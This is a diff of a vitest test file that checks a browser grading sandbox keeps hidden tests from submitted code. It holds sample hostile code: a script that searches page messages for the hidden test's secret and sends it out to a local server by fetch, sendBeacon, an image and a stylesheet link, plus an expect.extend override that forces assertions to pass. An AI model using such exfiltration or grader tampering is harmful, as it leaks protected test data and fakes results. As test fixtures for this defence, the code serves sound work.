@@ -3,7 +3,8 @@ import { createServer } from "node:http";
 import { chromium } from "playwright-core";
 import { afterAll, beforeAll, describe, expect, it } from "vitest";
 
-import { createPasses } from "./passes.mjs";
+import { withControls } from "./controls.mjs";
+import { openProject } from "./passes.mjs";
 
 /** A folder with `sandpack/` and `sandpack-client.bundle.mjs`, as in the image. */
 const runtimeDir = process.env.BROWSER_RUNTIME_DIR ?? "";
@@ -11,7 +12,6 @@ const isMissing = !existsSync(`${runtimeDir}/sandpack`) && !process.env.CI;
 
 describe.skipIf(isMissing)("a run in the browser", () => {
   let browser;
-  let passes;
 
   beforeAll(async () => {
     const launch = () =>
@@ -21,12 +21,8 @@ describe.skipIf(isMissing)("a run in the browser", () => {
       });
     // The first start on a fresh CI machine can be slow, or hang.
     browser = await launch().catch(launch);
-    passes = await createPasses({ browser, runtimeDir });
   }, 90_000);
-  afterAll(async () => {
-    await passes?.close();
-    await browser?.close();
-  });
+  afterAll(() => browser?.close());
 
   const tests = `
     import { add } from "./app";
@@ -45,24 +41,28 @@ describe.skipIf(isMissing)("a run in the browser", () => {
       return 0;
     };`;
 
+  const projectOf = (code, files) => ({
+    template: "vanilla",
+    files: Object.fromEntries(
+      Object.entries({
+        "/package.json": '{ "main": "/index.js", "dependencies": {} }',
+        "/index.html": "<body></body>",
+        "/index.js": 'import "./app";',
+        "/app.js": code,
+        ...files,
+      }).map(([path, text]) => [path, { code: text }]),
+    ),
+  });
+  const namesOf = ({ testsByPath }) =>
+    Object.values(testsByPath ?? {})
+      .flat()
+      .map(({ name, status }) => `${name}: ${status}`);
+
   const run = async (code, files = {}) => {
-    const { testsByPath, ...outcome } = await passes.run({
-      template: "vanilla",
-      files: Object.fromEntries(
-        Object.entries({
-          "/package.json": '{ "main": "/index.js", "dependencies": {} }',
-          "/index.html": "<body></body>",
-          "/index.js": 'import "./app";',
-          "/app.js": code,
-          "/app.test.js": tests,
-          ...files,
-        }).map(([path, text]) => [path, { code: text }]),
-      ),
-    });
-    const results = (testsByPath?.["/app.test.js"] ?? []).map(
-      ({ name, status }) => `${name}: ${status}`,
-    );
-    return { ...outcome, results };
+    const project = projectOf(code, { "/app.test.js": tests, ...files });
+    const opened = await openProject({ browser, runtimeDir, project });
+    await opened.close();
+    return { ...opened.outcome, results: namesOf(opened.outcome) };
   };
 
   it("reports what passes and what does not", async () => {
@@ -208,5 +208,138 @@ describe.skipIf(isMissing)("a run in the browser", () => {
       },
     );
     expect(outcome.results).toEqual([]);
+  });
+
+  describe("with hidden tests", () => {
+    const SECRET = "keeps the secret 4711";
+    const hidden = `
+      import { add } from "../app";
+      it("${SECRET}", () => { expect(add(20, 22)).toBe(42); });`;
+
+    const runBoth = async (code, hiddenTests = hidden) => {
+      const opened = await openProject({
+        browser,
+        runtimeDir,
+        project: projectOf(code, { "/app.test.js": tests }),
+        hasNext: true,
+      });
+      let controls;
+      const outcome = await opened.change(async () => {
+        controls = withControls(
+          projectOf(code, { "/__hidden__/final.test.js": hiddenTests }),
+        );
+        return controls.project;
+      });
+      await opened.close();
+      const checked = controls.check(outcome);
+      return { first: opened.outcome, ...checked, results: namesOf(checked) };
+    };
+
+    it("runs them on their own, and says only what they did", async () => {
+      const right = await runBoth("export const add = (a, b) => a + b;");
+      expect(namesOf(right.first)).toEqual(["adds: pass", "adds lists: pass"]);
+      expect(right.results).toEqual([`${SECRET}: pass`]);
+      expect(right.isTampered).toBe(false);
+
+      const wrong = await runBoth("export const add = (a, b) => a - b;");
+      expect(wrong.results).toEqual([`${SECRET}: fail`]);
+      expect(wrong.isTampered).toBe(false);
+    });
+
+    /** Has the project sent once more, and looks for the hidden tests in it. */
+    const search = `
+      const found = [];
+      const look = (value, depth = 0) => {
+        if (depth > 6 || found.length > 50) return;
+        if (typeof value === "string") { const at = value.indexOf("47" + "11"); if (at >= 0) found.push(value.slice(at - 20, at + 20)); return; }
+        if (!value || typeof value !== "object") return;
+        for (const key of Object.keys(value)) { try { look(value[key], depth + 1); } catch {} }
+      };
+      window.addEventListener("message", (event) => look(event.data));
+      if (!globalThis.hasAsked) {
+        globalThis.hasAsked = true;
+        top.postMessage({ type: "initialized", codesandbox: true }, "*");
+      }`;
+
+    it("does not have them in the page while the network is open", async () => {
+      const { first } = await runBoth(`
+        ${search}
+        export const add = () => { throw new Error("FOUND " + JSON.stringify(found)); };`);
+      const told = JSON.stringify(first);
+      expect(told).toContain("FOUND []");
+      expect(told).not.toContain("4711");
+    });
+
+    // Whatever else could get out is cut off with the network of the container,
+    // see src/browser-runner.test.ts.
+    it("lets no request out of the page while they are there", async () => {
+      let asked = [];
+      const server = createServer((request, response) => {
+        asked.push(request.url);
+        response.setHeader("access-control-allow-origin", "*");
+        response.end("ok");
+      });
+      await new Promise((resolve) => server.listen(0, "127.0.0.1", resolve));
+      const address = `127.0.0.1:${server.address().port}`;
+      const code = `
+        ${search}
+        const send = () => {
+          const text = encodeURIComponent(found.join() || "nothing yet");
+          const to = "http://${address}/" + text;
+          try { fetch(to, { mode: "no-cors" }).catch(() => {}); } catch {}
+          try { navigator.sendBeacon(to, text); } catch {}
+          try { new Image().src = to; } catch {}
+          try { document.head.append(Object.assign(document.createElement("link"), { rel: "stylesheet", href: to })); } catch {}
+        };
+        send();
+        window.addEventListener("message", () => setTimeout(send));
+        export const add = (a, b) => { send(); return a + b; };`;
+      // Slow enough that a request is out before the page is closed.
+      const hiddenTests = `${hidden}
+        it("waits", () => new Promise((resolve) => setTimeout(resolve, 1500)));`;
+      const secrets = () => asked.filter((url) => url.includes("4711"));
+
+      // With a network the same code would get them out.
+      const open = await openProject({
+        browser,
+        runtimeDir,
+        project: projectOf(code, { "/__hidden__/final.test.js": hiddenTests }),
+      });
+      await open.close();
+      expect(secrets()).not.toEqual([]);
+
+      asked = [];
+      await runBoth(code, hiddenTests);
+      server.close();
+      expect(asked).not.toEqual([]);
+      expect(secrets()).toEqual([]);
+    });
+
+    it("gives them the packages and data of the first run", async () => {
+      let answers = 0;
+      const server = createServer((_request, response) => {
+        answers += 1;
+        response.setHeader("access-control-allow-origin", "*");
+        response.end(JSON.stringify({ answers }));
+      });
+      await new Promise((resolve) => server.listen(0, "127.0.0.1", resolve));
+      const { results } = await runBoth(
+        `const load = fetch("http://127.0.0.1:${server.address().port}/users");
+         export const add = () => load.then((response) => response.json());`,
+        `import { add } from "../app";
+         it("has data", async () => { expect(await add()).toEqual({ answers: 1 }); });`,
+      );
+      server.close();
+      expect(results).toEqual(["has data: pass"]);
+    });
+
+    it("counts nothing when the test tools do not work any more", async () => {
+      // The student's code cannot reach them, so here the tests break them.
+      const { isTampered } = await runBoth(
+        "export const add = () => 0;",
+        `expect.extend({ toBe: () => ({ pass: true }) });${hidden}`,
+      );
+      expect(isTampered).toBe(true);
+    });
   });
 });
